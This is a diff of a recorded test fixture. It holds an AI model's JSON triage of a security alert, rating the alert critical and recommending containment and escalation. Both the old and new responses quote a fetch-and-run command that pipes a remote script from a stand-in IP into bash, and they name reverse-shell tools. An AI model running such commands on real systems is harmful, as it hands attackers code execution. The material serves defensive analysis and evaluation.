@@ -1,14 +1,14 @@
 {
   "case_id": "EXEC-005",
-  "prompt_sha256": "1d1c9fb27fd9c5ef24ff39bebaa0af7d3b2d846ddb3e582a898085fde066dae5",
+  "prompt_sha256": "0758c8b966c2d47584448dba84378370d007bc691cf6887ffa831c16c4c84419",
   "model": "claude-opus-5-5",
-  "response_text": "{\"severity\": \"critical\", \"confidence\": \"high\", \"mitre_techniques\": [\"T1059.004\"], \"summary\": \"The web server user www-data on srv-web-04 piped a remote script from 198.51.100.9 straight into bash right after a request to an upload endpoint, which strongly suggests web shell or command injection exploitation leading to remote code execution.\", \"recommended_actions\": [\"Isolate srv-web-04 from the network to stop further attacker activity or lateral movement, and preserve memory and disk for forensics\", \"Block 198.51.100.9 at the perimeter and search proxy, firewall and DNS logs for other hosts contacting this IP\", \"Review web access logs for the upload endpoint request and nearby requests for web shell names (e.g., shell.php, c99.php) and command injection characters (;, |, &&, backticks)\", \"Inspect the web root and upload directories for newly written files, and if possible retrieve and analyze x.sh\", \"Check for persistence and follow-on activity on the host, including changes to authorized_keys, /etc/passwd or /etc/shadow, reverse shells (bash -i, netcat), crypto miner processes, and outbound data transfers via curl or scp\", \"Escalate to Tier 2/IR, open an incident, and plan credential rotation for any secrets stored on or reachable from srv-web-04\"], \"escalate\": true, \"reasoning\": \"The threat intel describes T1059.004 Unix Shell as bash or sh executing curl/wget piped to an interpreter, which exactly matches 'curl -s http://198.51.100.9/x.sh | bash'. The command ran as the web service account www-data right after an upload endpoint request, which fits the documented Linux attacker behaviors of installing a web shell on a web server and the web log indicators for web shell access and command injection, pointing to successful remote code execution. Because the attacker can now run arbitrary code and may deploy persistence, miners, reverse shells, or exfiltration tools, this calls for immediate containment and escalation.\"}",
+  "response_text": "{\"severity\":\"critical\",\"confidence\":\"high\",\"mitre_techniques\":[\"T1059.004\",\"T1190\",\"T1105\",\"T1505.003\"],\"summary\":\"The web service account www-data on srv-web-04 ran 'curl -s http://198.51.100.9/x.sh | bash' right after a request to an upload endpoint, which points to web exploitation or a web shell followed by remote script download and execution.\",\"recommended_actions\":[\"Isolate srv-web-04 from the network and preserve memory, disk, and web server logs for forensics\",\"Block 198.51.100.9 at the perimeter and search proxy, DNS, and firewall logs for other hosts contacting it\",\"Review the upload endpoint request and the upload directories for web shells (e.g., .php or .aspx files) and the source IP of the triggering request\",\"Retrieve and analyze x.sh if possible, and hunt for persistence such as authorized_keys changes, cron jobs, reverse shells, or crypto miners\",\"Review child processes of the web server and www-data activity around the alert time, and check for outbound connections or data exfiltration\"],\"escalate\":true,\"reasoning\":\"The context names bash or sh running curl piped to an interpreter as T1059.004 Unix Shell, and it lists installing a web shell on a web server as a common Linux attacker behavior. Seeing this from www-data right after an upload request strongly suggests an exploit attempt leading to remote code execution, so the alert is critical and needs escalation.\"}",
   "stop_reason": "end_turn",
   "usage": {
-    "input_tokens": 1189,
-    "output_tokens": 669
+    "input_tokens": 1404,
+    "output_tokens": 482
   },
-  "latency_seconds": 6.605,
-  "git_sha": "bb7ff7b",
-  "recorded_at": "2026-12-05T03:43:59Z"
+  "latency_seconds": 5.881,
+  "git_sha": "d87d887",
+  "recorded_at": "2026-12-05T04:00:54Z"
 }
